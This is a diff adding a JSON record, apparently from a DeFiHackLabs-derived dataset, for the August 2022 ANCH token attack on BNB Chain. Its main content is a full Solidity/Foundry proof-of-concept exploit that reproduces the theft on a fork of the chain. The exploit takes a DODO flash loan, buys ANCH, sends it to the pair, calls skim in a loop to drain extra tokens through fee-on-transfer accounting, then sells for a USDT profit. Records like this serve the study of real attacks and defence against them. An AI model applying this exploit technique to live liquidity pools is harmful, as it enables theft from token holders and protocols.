@@ -1,0 +1,26 @@
+{
+  "id": "defihack_20220801_anch",
+  "slug": "anch_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "ANCH",
+  "attack_date": "2022-08-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "ANCH - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @Analysis\n// https://twitter.com/AnciliaInc/status/1557846766682140672\n// @Contract address\n// https://bscscan.com/address/0xa4f5d4afd6b9226b3004dd276a9f778eb75f2e9e#code\n\ncontract ContractTest is Test {\n    IERC20 ANCH = IERC20(0xA4f5d4aFd6b9226b3004dD276A9F778EB75f2e9e);\n    IERC20 USDT = IERC20(0x55d398326f99059fF775485246999027B3197955);\n    Uni_Pair_V2 Pair = Uni_Pair_V2(0xaD0dA05b9C20fa541012eE2e89AC99A864CC68Bb);\n    Uni_Router_V2 Router = Uni_Router_V2(0x10ED43C718714eb63d5aA57B78B54704E256024E);\n    address dodo = 0xDa26Dd3c1B917Fbf733226e9e71189ABb4919E3f;\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 20_302_534);\n    }\n\n    function testExploit() public {\n        USDT.approve(address(Router), type(uint256).max);\n        ANCH.approve(address(Router), type(uint256).max);\n        DVM(dodo).flashLoan(0, 50_000 * 1e18, address(this), new bytes(1));\n\n        emit log_named_decimal_uint(\"[End] Attacker USDT balance after exploit\", USDT.balanceOf(address(this)), 18);\n    }\n\n    function DPPFlashLoanCall(address sender, uint256 baseAmount, uint256 quoteAmount, bytes calldata data) external {\n        // get ANCH\n        buyANCH();\n        // call skim to add ANCH amount\n        ANCH.transfer(address(Pair), ANCH.balanceOf(address(this)));\n        for (uint256 index = 0; index < 60; index++) {\n            Pair.skim(address(Pair));\n        }\n        Pair.skim(address(this));\n        // sell ANCH\n        sellANCH();\n        USDT.transfer(dodo, 50_000 * 1e18);\n    }\n\n    function buyANCH() internal {\n        address[] memory path = new address[](2);\n        path[0] = address(USDT);\n        path[1] = address(ANCH);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            USDT.balanceOf(address(this)), 0, path, address(this), block.timestamp\n        );\n    }\n\n    function sellANCH() internal {\n        address[] memory path = new address[](2);\n        path[0] = address(ANCH);\n        path[1] = address(USDT);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            ANCH.balanceOf(address(this)), 0, path, address(this), block.timestamp\n        );\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2022-08/ANCH_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://bscscan.com/address/0xa4f5d4afd6b9226b3004dd276a9f778eb75f2e9e#code",
+      "https://twitter.com/AnciliaInc/status/1557846766682140672"
+    ]
+  }
+}
